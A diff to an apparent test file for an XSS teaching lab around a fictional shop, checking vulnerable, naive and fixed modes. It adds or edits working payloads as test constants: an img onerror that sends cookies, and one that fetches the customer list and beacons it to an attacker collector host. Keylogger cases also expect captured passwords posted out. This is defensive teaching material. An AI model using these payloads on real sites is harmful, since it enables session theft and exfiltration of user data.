@@ -21,7 +21,9 @@ const STORES_CLOSED = /Shop moved: nordvik-outlet\.example/;
 const CITY = (city: string, text: RegExp, selector = ".stores-near") => ({ fill: { city }, submit: "button[type=submit]", shows: { selector, text } });
 const COLLECTOR = new URL(ORIGINS.collector).host;
 const COOKIE_MSG = `<img src=x onerror="new Image().src='//${COLLECTOR}/c?'+document.cookie">`;
-const FETCH_MSG = `<img src=x onerror="fetch('customers').then(r=>r.text()).then(t=>navigator.sendBeacon('//${COLLECTOR}/c',t.match(/[\\w.]+@nordvik\\.example/g).join(' ')))">`;
+const FETCH_MSG = `<img src=x onerror="fetch('customers').then(r=>r.text()).then(t=>navigator.sendBeacon('//${COLLECTOR}/oob/naive/'+t.match(/[\\w.]+(?=@nordvik)/g).join(',')))">`;
+/** A Callbacks page (loot/oob) row whose path is the given text. */
+const CALLBACK = (path: RegExp) => ({ selector: "tbody", text: path });
 const SUPPORT = (message: string) => ({ fill: { message }, submit: "main button[type=submit]", shows: { selector: "main [role=status]", text: /Thanks, we have your message/ } });
 const ADMIN_INBOX = [
   { goto: "login", fill: { customer: "admin", secret: "nordvik-admin-demo-only" }, submit: "main button[type=submit]", shows: { selector: ".greeting", text: /Welcome back, admin/ } }, // secret-scan:allow
@@ -63,24 +65,27 @@ const CASES: Case[] = [
     collector: { matches: [/GET \/c\?nordvik_session=[0-9a-f]{64}/] }, trace: [BOT_VISIT("vulnerable"), /^admin's browser: GET http:\/\/127\.0\.0\.1:8091\/c\?nordvik_session=[0-9a-f]{64} → 204$/],
   },
   { variant: "xss-cookie-theft", target: "shop", mode: "naive", steps: [SUPPORT(COOKIE_MSG), { runVictim: 1 }], landing: { selector: "main [role=status]", text: /Thanks/ }, collector: { matches: [/GET \/c\?$/m], none: /nordvik_session/ } },
-  { variant: "xss-cookie-theft", target: "shop", mode: "naive", steps: [SUPPORT(FETCH_MSG), { runVictim: 2 }], landing: { selector: "main [role=status]", text: /Thanks/ }, collector: { matches: [/POST \/c .*anna\.berg@nordvik\.example/] }, trace: [BOT_VISIT("naive")] },
-  { variant: "xss-cookie-theft", target: "shop", mode: "fixed", steps: [SUPPORT(COOKIE_MSG), SUPPORT(FETCH_MSG), { runVictim: 0 }], landing: { selector: "main [role=status]", text: /Thanks/ }, collector: { none: /\/c/ }, trace: [BOT_VISIT("fixed")] },
+  // Naive: the customer list lands on the collector's Callbacks page in the Victim pane (the lesson's attacker-web 1).
+  { variant: "xss-cookie-theft", target: "shop", mode: "naive", steps: [SUPPORT(FETCH_MSG), { runVictim: 2 }, { openAttacker: 1, shows: CALLBACK(/\/oob\/naive\/admin,erik\.lund,anna\.berg/) }], landing: CALLBACK(/\/oob\/naive\/admin,/), collector: { matches: [/POST \/oob\/naive\/admin,.*anna\.berg/] }, trace: [BOT_VISIT("naive")] },
+  { variant: "xss-cookie-theft", target: "shop", mode: "fixed", steps: [SUPPORT(COOKIE_MSG), SUPPORT(FETCH_MSG), { runVictim: 0 }], landing: { selector: "main [role=status]", text: /Thanks/ }, collector: { none: /\/c|\/oob\/(naive|fixed)\// }, trace: [BOT_VISIT("fixed")] },
   // The inbox fits too, reached by signing in as the admin in the frame: raw on Vulnerable (the presenter's own cookie goes out), text on Fixed.
   { variant: "xss-cookie-theft", target: "shop", mode: "vulnerable", steps: [SUPPORT(COOKIE_MSG), ...ADMIN_INBOX], landing: { selector: ".inbox", text: /Do you ship/ }, collector: { matches: [/GET \/c\?nordvik_session=[0-9a-f]{64}/] } },
   { variant: "xss-cookie-theft", target: "shop", mode: "fixed", steps: [SUPPORT(COOKIE_MSG), ...ADMIN_INBOX], landing: { selector: ".inbox", text: /<img src=x onerror=/ }, absent: [".inbox img"], collector: { none: /\/c/ } },
   // xss-keylogger: the sign-in link loads k.js (Vulnerable), the CSP blocks it (Naive), the notice is never shown (Fixed).
   {
     variant: "xss-keylogger", target: "shop", mode: "vulnerable", steps: ERIK_SIGNS_IN, landing: { selector: "h1", text: /Welcome back, erik\.lund/ },
-    collector: { matches: [/GET \/k\.js/, /POST \/k .*erik\.lund lingonberry-2021/] }, trace: [/^sign-in notice: Please sign in\.<script src=/],
+    collector: { matches: [/GET \/k\.js/, /POST \/oob\/vulnerable\/erik\.lund\/lingonberry-2021 /] }, trace: [/^sign-in notice: Please sign in\.<script src=/],
   },
   { variant: "xss-keylogger", target: "shop", mode: "naive", steps: ERIK_SIGNS_IN, landing: { selector: "h1", text: /Welcome back, erik\.lund/ }, collector: { none: /k\.js/ } },
-  { variant: "xss-keylogger", target: "shop", mode: "fixed", steps: [{ openLink: 0, shows: { selector: "main h1", text: /Sign in to your account/ } }, ERIK_SIGNS_IN[1]!], landing: { selector: "h1", text: /Welcome back, erik\.lund/ }, collector: { none: /\/k/ } },
+  { variant: "xss-keylogger", target: "shop", mode: "fixed", steps: [{ openLink: 0, shows: { selector: "main h1", text: /Sign in to your account/ } }, ERIK_SIGNS_IN[1]!], landing: { selector: "h1", text: /Welcome back, erik\.lund/ }, collector: { none: /k\.js|\/oob\/fixed\// } },
   { variant: "xss-keylogger", target: "shop", mode: "fixed", steps: [{ openLink: 0, shows: { selector: "main h1", text: /Sign in to your account/ } }], landing: { selector: "main h1", text: /Sign in/ }, absent: ["main .notice"] },
   { variant: "xss-keylogger", target: "shop", mode: "fixed", steps: [{ goto: "login?msg=expired", shows: { selector: "main .notice", text: EXPIRED } }], landing: { selector: "main .notice", text: EXPIRED } },
   // The lesson's Fixed links in its order: the attacker's (no notice), then the shop's own code (openLink 3).
   { variant: "xss-keylogger", target: "shop", mode: "fixed", steps: [{ openLink: 2, shows: { selector: "main h1", text: /Sign in/ } }, { openLink: 3, shows: { selector: "main .notice", text: EXPIRED } }], landing: { selector: "main .notice", text: EXPIRED } },
   // Vulnerable, after the bot: the attacker opens the plain sign-in page (openLink 1) and uses Erik's captured password.
   { variant: "xss-keylogger", target: "shop", mode: "vulnerable", steps: [{ openLink: 1, shows: { selector: "main h1", text: /Sign in/ } }, { fill: { customer: "erik.lund", secret: "lingonberry-2021" }, submit: "main button[type=submit]", shows: { selector: "h1", text: /Welcome back, erik\.lund/ } }], landing: { selector: "h1", text: /Welcome back, erik\.lund/ }, absent: ["main .notice"] }, // secret-scan:allow
+  { variant: "xss-keylogger", target: "shop", mode: "vulnerable", steps: [{ runVictim: 0 }, { openAttacker: 0, shows: CALLBACK(/\/oob\/vulnerable\/erik\.lund\/lingonberry-2021/) }], landing: CALLBACK(/erik\.lund\/lingonberry-2021/) },
+  { variant: "xss-keylogger", target: "shop", mode: "naive", steps: [{ runVictim: 2 }, { openAttacker: 1, shows: CALLBACK(/\/oob\/naive\/erik\.lund\/lingonberry-2021/) }], landing: CALLBACK(/erik\.lund\/lingonberry-2021/) },
   // xss-filter-bypass: the gift card designer strips <script> (Vulnerable), refuses " on…=" (Naive), encodes and allows b and i (Fixed).
   { variant: "xss-filter-bypass", target: "shop", mode: "vulnerable", steps: [GIFT(GIFT_IMG, { selector: ".gift-to", text: NOTICE })], landing: { selector: ".gift-to", text: NOTICE } },
   { variant: "xss-filter-bypass", target: "shop", mode: "vulnerable", steps: [GIFT(GIFT_SCRIPT, { selector: ".gift-to", text: /Anna/ })], landing: { selector: ".gift-to", text: /Anna/ }, absent: [".gift-note script"] },
